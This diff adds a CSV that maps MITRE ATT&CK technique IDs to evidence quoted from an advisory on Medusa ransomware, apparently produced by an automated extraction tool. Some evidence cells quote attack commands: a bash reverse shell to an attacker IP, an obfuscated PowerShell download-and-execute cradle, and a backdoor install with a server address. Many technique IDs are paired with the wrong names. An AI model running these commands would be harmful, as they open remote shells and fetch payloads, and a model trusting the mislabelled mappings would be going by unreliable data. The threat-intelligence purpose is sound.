@@ -1,0 +1,47 @@
+technique_id,technique_name,evidence,chunk,valid_id,evidence_found
+T1566.001,Bribery of Initial Access Brokers,"Medusa actors are known to make use of common techniques, such as:  Phishing campaigns as a primary method for stealing victim credentials .  Exploitation of unpatched software vulnerabilities through Common Vulnerabilities and Exposures (CVEs) such as: o ScreenConnect vulnerability CVE-2024-1709.",3,True,False
+T1210.001,Exploitation of Vulnerabilities,o Exploitation of unpatched software vulnerabilities through Common Vulnerabilities and Exposures (CVEs) such as: o ScreenConnect vulnerability CVE-2024-1709 [CWE-288: Authentication Bypass Using an Alternate Path or Channel]. o Fortinet EMS SQL injection vulnerability CVE-2023-48788 [CWE 89: SQL注射],3,False,False
+T1059.001,Use of Dynamic Resolution,"Medusa actors make use of Interactsh dynamic URLs to verify successful exploitation. Specifically, actors send HTTP requests to one of the Interactsh domains—oast[.]site, oast[.]pro, or oast[.]fun—embedding subdomain data that identifies the compromised host.",4,True,True
+T1003.001,Network Exploration,"Medusa actors use living off the land (LOTL) techniques and legitimate tools, such as Advanced IP Scanner and SoftPerfect Network Scanner for initial user, system, and network enumeration.",4,True,True
+T1003.002,Port and Service Discovery,"Once a foothold in a victim network is established, commonly scanned ports include: 21 (FTP), 22 (SSH), 23 (Telnet), 80 (HTTP), 115 (SFTP), 443 (HTTPS), 1433 (SQL database), 3050 (Firebird database), 3128 (HTTP web proxy), 3306 (MySQL database), 3389 (RDP).",4,True,False
+T1003.003,System Information Discovery,Medusa actors use Windows Management Instrumentation (WMI) for querying system information.,4,True,True
+T1027.001,Ingress Tool Transfer,Medusa actors use PowerShell and the Windows Command Prompt (cmd.exe) for network and filesystem enumeration and to utilize Ingress Tool Transfer capabilities.,4,True,False
+T1027.002,Exfiltration Over Alternative Protocol,Medusa actors use Interactsh dynamic URLs to verify successful exploitation.,4,True,False
+T1027.003,Exfiltration Over Alternative Protocol (HTTP),Medusa actors use Interactsh dynamic URLs to verify successful exploitation.,4,True,False
+T1027.004,Exfiltration Over Alternative Protocol (HTTPS),Medusa actors use Interactsh dynamic URLs to verify successful exploitation.,4,True,False
+T1027.005,Exfiltration Over Alternative Protocol (FTP),Medusa actors use Interactsh dynamic URLs to verify successful exploitation.,4,True,False
+T1027.006,Exfiltration Over Alternative Protocol (SFTP),Medusa actors use Interactsh dynamic URLs to verify successful exploitation.,4,True,False
+T1027.007,Exfiltration Over Alternative Protocol (Telnet),Medusa actors use Interactsh dynamic URLs to verify successful exploitation.,4,True,False
+T1027.008,Exfiltration Over Alternative Protocol (SSH),Medusa actors use Interactsh dynamic URLs to verify successful exploitation.,4,True,False
+T1027.001,PowerShell Obfuscation,powershell -nop -c $x = 'D' + 'Own' + 'LOa' + 'DfI' + 'le'; Invoke-Expression (New-Object Net.WebClient).$x.Invoke(http://<ip>/<RAS tool>.msi),5,True,False
+T1059.001,PowerShell,powershell -exec bypass -enc <base64 encrypted command string>,5,True,True
+T1059.001,PowerShell,"powershell -nop -w hidden -noni -ep bypass &([scriptblock]::create(( New-Object System.IO.StreamReader( New-Object System.IO.Compression.GzipStream(( New-Object System.IO.MemoryStream(,[System.Convert]::FromBase64String( (('<base64 payload string>')-f'<character replacement 0>','<character 1>', '<c ",5,True,False
+T1059.001,PowerShell,"Installed using PowerShell on victim’s machine: TLP:CLEAR CISA | FBI | HHS Page 9 of 29 | Product ID: AA25-071A TLP:CLEAR • $env:NZ_SERVER=""83.138.53.139:80"";$env:NZ_TLS=""false"";$env:NZ_CLIENT_S ECRET=""…""; [Net.ServicePointManager]::SecurityProtocol = [Net.SecurityProtocolType]::Ssl3 -bor [Net.Secur",6,True,True
+T1089,Web Shell,Apache/PHP Web Shell o file_save.php executes the contents of a POST request sent to /file_save on a victim web server.,6,False,True
+T1089.001,Web Shell - PHP,Apache/PHP Web Shell o file_save.php executes the contents of a POST request sent to /file_save on a victim web server.,6,False,True
+T1133,Reverse Shell,Bash Reverse Shell o Use of native Linux commands to create a reverse Transmission Control Protocol (TCP) connection to threat actor infrastructure: • bash -i >& /dev/tcp/<attacker IP>/4444 0>&1 • bash -i >& /dev/tcp/<attacker IP>/443 0>&1,6,True,True
+T1021.001,Remote Desktop Protocol (RDP) - Client-to-Server,Medusa actors use these tools—in combination with Remote Desktop Protocol (RDP) [ 32 T 1021.001] and PsExec —to move laterally through the network and identify files for exfiltration and encryption.,6,True,False
+T1059.002,PowerShell - Remote Execution,Medusa actors use PsExec to:  Copy (-c) one script from various batch scripts on the current machine to the remote machine and execute it with system-level privileges (-s).,6,True,True
+T1059.002,PowerShell - Remote Execution,Medusa actors use PsExec to:  Execute an already existing local file on a remote machine with system-level privileges.,6,True,False
+T1028,Remote Services,Medusa actors use a variety of legitimate remote monitoring and management (RMM) software.,6,False,False
+T1072,System Owner/User Discovery,"Medusa actors use Sysinternals PsExec, PDQ Inventory/Deploy, or BigFix [T 1072] to deploy the encryptor, gaze.exe, on files across the network—with the actors disabling Windows Defender and other antivirus services on specific targets.",8,True,False
+T1486,Data Encrypted for Impact,"Encrypted files have a .medusa file extension. The process gaze.exe terminates all services related to backups, security, databases, communication, file sharing, and websites, and then deletes shadow copies and encrypts files with AES-256 before dropping the ransom note.",8,True,True
+T1036,Remote File Copy,"Medusa actors use a custom PDQ Deploy playbook to: 1. Run a PowerShell base64 encoded command to exclude the entire C: drive from Windows Defender. 2. Use robocopy to copy gaze.exe into C:\in\
+via the RunFileCopy.cmd script.",8,True,False
+T1028,System Service Discovery,Medusa actors use a custom PDQ Deploy playbook to: 1. Run a PowerShell base64 encoded command to exclude the entire C: drive from Windows Defender. 2. Use robocopy to copy gaze.exe into C:\\bin\\nvia the RunFileCopy.cmd script.,8,False,False
+T1059.001,Command and Scripting Interpreter: Windows Command Shell,"3. Verify if gaze.exe exists, then run it via the command.cmd script. 4. Use command.cmd script to return a print statement indicating if gaze.exe was found.",8,True,True
+T1021.001,Remote System Discovery,Medusa actors use a custom PDQ Deploy playbook to: 1. Run a PowerShell base64 encoded command to exclude the entire C: drive from Windows Defender. 2. Use robocopy to copy gaze.exe into C:\\bin\\nvia the RunFileCopy.cmd script.,8,True,False
+T1097,Remote File Copy,"Medusa actors also make use of an ESXi host profile to change root passwords on Linux machines. Encrypted files have a .medusa file extension. The process gaze.exe terminates all services related to backups, security, databases, communication, file sharing, and websites, and then deletes shadow copy",8,False,False
+T1021.003,Remote System Discovery,Medusa actors also make use of an ESXi host profile to change root passwords on Linux machines.,8,True,True
+T1021.002,Remote System Discovery,Medusa actors also make use of an ESXi host profile to change root passwords on Linux machines.,8,True,True
+T1021.004,Remote System Discovery,Medusa actors also make use of an ESXi host profile to change root passwords on Linux machines.,8,True,True
+T1021.005,Remote System Discovery,Medusa actors also make use of an ESXi host profile to change root passwords on Linux machines.,8,True,True
+T1021.006,Remote System Discovery,Medusa actors also make use of an ESXi host profile to change root passwords on Linux machines.,8,True,True
+T1098.001,Reverse Shell,Bash TCP reverse shell destination 185.135.86[.]185,10,True,True
+T1098.004,Remote Services,"IP used to access BeyondTrust session (ExpressVPN) 23.234.89[.]195, 146.70.172[.]247, 155.2.215[.]69, 185.238.231[.]4, 185.238.231[.]77, 185.238.231[.]85",10,True,False
+T1098.005,Remote Services,"IP associated with SimpleHelp session 185.238.231[.]16, 185.238.231[.]98, 85.155.186[.]121",10,True,False
+T1098.006,Remote Services,IP associated with Nezha backdoor 83.138.53[.]139,10,True,False
+T1059.002,Command and Scripting Interpreter,command.cmd 04b13b6cd5e5291b1cde78975a140feea 7fd3bc3777c53caa1ab33426c83bfcc,10,True,True
+T1059.003,Command and Scripting Interpreter,Main_new.exe 2df705c9be0465f1c73a9f5d35147723deb16b5e,10,True,True
+T1059.004,Command and Scripting Interpreter,RunFileCopy.cmd b29defbbc4ebaa243c1712ccc4943374f 1b6fb864c39ed9f70fceb17eee098db,10,True,True
+T1059.005,Command and Scripting Interpreter,Ngconf.txt 8f11d9067da087cb4185fa804caac2df,10,True,True
